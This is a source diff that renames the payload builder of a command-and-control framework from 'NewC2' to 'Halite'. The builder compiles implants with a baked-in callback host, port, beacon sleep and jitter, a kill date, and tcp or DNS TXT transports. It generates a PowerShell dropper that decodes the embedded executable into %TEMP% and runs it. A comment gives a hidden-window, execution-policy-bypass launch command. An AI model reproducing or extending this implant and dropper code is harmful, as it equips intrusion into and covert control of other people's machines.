@@ -1,7 +1,7 @@
 require "file_utils"
 require "./models"
 
-module NewC2
+module Halite
   # Compiles the implant tree into a standalone payload. Builds are serialized
   # (one at a time) and run on their own fiber: the requesting route returns
   # immediately and the outcome is broadcast on the event hub as
@@ -18,14 +18,14 @@ module NewC2
 
     # Per-payload working directory and artifact path under the build dir.
     def self.payload_dir(id : Int64) : String
-      File.join(NewC2.config.build_dir, "payload-#{id}")
+      File.join(Halite.config.build_dir, "payload-#{id}")
     end
 
     def self.payload_file(id : Int64, artifact : String) : String
       name = case artifact
-             when "ps1" then "newc2.ps1"
-             when "bin" then "newc2.bin"
-             else "newc2.exe"
+             when "ps1" then "geode.ps1"
+             when "bin" then "geode.bin"
+             else "geode.exe"
              end
       File.join(payload_dir(id), name)
     end
@@ -56,8 +56,8 @@ module NewC2
         log = "builder error: #{ex.message}"
       end
 
-      updated = NewC2.store.update_payload(payload.id, status, size, tail(log, LOG_TAIL_BYTES))
-      NewC2.hub.broadcast do |b|
+      updated = Halite.store.update_payload(payload.id, status, size, tail(log, LOG_TAIL_BYTES))
+      Halite.hub.broadcast do |b|
         b.object do
           b.field "type", status == "ready" ? "payload_ready" : "payload_failed"
           if updated
@@ -79,7 +79,7 @@ module NewC2
     private def compile(payload : Payload) : {status: String, size: Int64, log: String}
       dir = self.class.payload_dir(payload.id)
       bin = payload.artifact == "bin"
-      out_path = File.join(dir, bin ? "newc2.bin" : "newc2.exe")
+      out_path = File.join(dir, bin ? "geode.bin" : "geode.exe")
       # Wipe the build dir first: the -D defines ride on the command line, so
       # make's timestamp-based up-to-date check would otherwise reuse stale
       # objects (and a stale binary) whenever a payload id is recycled or a
@@ -102,7 +102,7 @@ module NewC2
         "BUILD=#{dir}",
         bin ? "PIC_OUT=#{out_path}" : "OUT=#{out_path}",
         "EXTRA_CPPFLAGS=#{defines_for(payload)}",
-        "NEWC2_HASH_SALT=#{salt}",
+        "HALITE_HASH_SALT=#{salt}",
       ]
 
       proc = Process.new("make", args, output: Process::Redirect::Pipe, error: Process::Redirect::Pipe)
@@ -162,7 +162,7 @@ module NewC2
     # with the binary base64-embedded in a literal here-string, so the whole
     # implant ships as one file that decodes itself to %TEMP% and runs.
     private def wrap_ps1(exe_path : String) : String
-      ps1_path = File.join(File.dirname(exe_path), "newc2.ps1")
+      ps1_path = File.join(File.dirname(exe_path), "geode.ps1")
       encoded = Base64.strict_encode(File.read(exe_path))
       File.write(ps1_path, dropper_script(encoded))
       ps1_path
@@ -172,10 +172,10 @@ module NewC2
     # BOM-less .ps1 files); base64 is wrapped at 76 columns for humans.
     private def dropper_script(base64 : String) : String
       String.build do |io|
-        io << "# new_c2 implant dropper - the Windows implant, base64-embedded.\r\n"
+        io << "# geode implant dropper - the Windows implant, base64-embedded.\r\n"
         io << "# Run on the target: powershell -nop -w hidden -ExecutionPolicy Bypass -File dropper.ps1\r\n"
         io << "$ErrorActionPreference = 'Stop'\r\n"
-        io << "$exePath = Join-Path $env:TEMP ('newc2_' + [Guid]::NewGuid().ToString('N') + '.exe')\r\n"
+        io << "$exePath = Join-Path $env:TEMP ('geode_' + [Guid]::NewGuid().ToString('N') + '.exe')\r\n"
         io << "[IO.File]::WriteAllBytes($exePath, [Convert]::FromBase64String(@'\r\n"
         bytes = base64.to_slice
         offset = 0
@@ -205,30 +205,30 @@ module NewC2
     # the baked defines (the stub-tree builds never see them).
     def defines_for(payload : Payload) : String
       String.build do |io|
-        io << "-DNEWC2_HOST='\"" << payload.host << "\"'"
-        io << " -DNEWC2_PORT=" << payload.port.to_s
-        io << " -DNEWC2_PAYLOAD_ID=" << payload.id.to_s
-        io << " -DNEWC2_SLEEP=" << payload.sleep.to_s
-        io << " -DNEWC2_JITTER=" << payload.jitter.to_s
-        if (date = payload.kill_date) && (epoch = NewC2.parse_kill_date(date))
+        io << "-DHALITE_HOST='\"" << payload.host << "\"'"
+        io << " -DHALITE_PORT=" << payload.port.to_s
+        io << " -DHALITE_PAYLOAD_ID=" << payload.id.to_s
+        io << " -DHALITE_SLEEP=" << payload.sleep.to_s
+        io << " -DHALITE_JITTER=" << payload.jitter.to_s
+        if (date = payload.kill_date) && (epoch = Halite.parse_kill_date(date))
           # Kill date: the implant exits cleanly once the UTC wall clock
           # reaches this epoch (no farewell check-in). The route validated
           # the stored date; parse_kill_date is total for it (nil = blank).
-          io << " -DNEWC2_KILL_EPOCH=" << epoch.to_s
+          io << " -DHALITE_KILL_EPOCH=" << epoch.to_s
         end
         unless payload.transport == "http"
-          # Non-default transports (tcp: raw NC2 frames on a bare socket,
+          # Non-default transports (tcp: raw Halite frames on a bare socket,
           # dns: TXT queries to a nameserver) are baked in explicitly.
-          io << " -DNEWC2_TRANSPORT='\"" << payload.transport << "\"'"
+          io << " -DHALITE_TRANSPORT='\"" << payload.transport << "\"'"
         end
         if payload.transport == "dns"
           # DNS payloads talk TXT queries to the nameserver: the zone
           # domain rides along as a define.
-          io << " -DNEWC2_DNS_DOMAIN='\"" << payload.dns_domain.not_nil! << "\"'"
+          io << " -DHALITE_DNS_DOMAIN='\"" << payload.dns_domain.not_nil! << "\"'"
         end
         if payload.debug
           # Debug builds light up the implant's stderr logging (util.h).
-          io << " -DNEWC2_DEBUG"
+          io << " -DHALITE_DEBUG"
         end
       end
     end
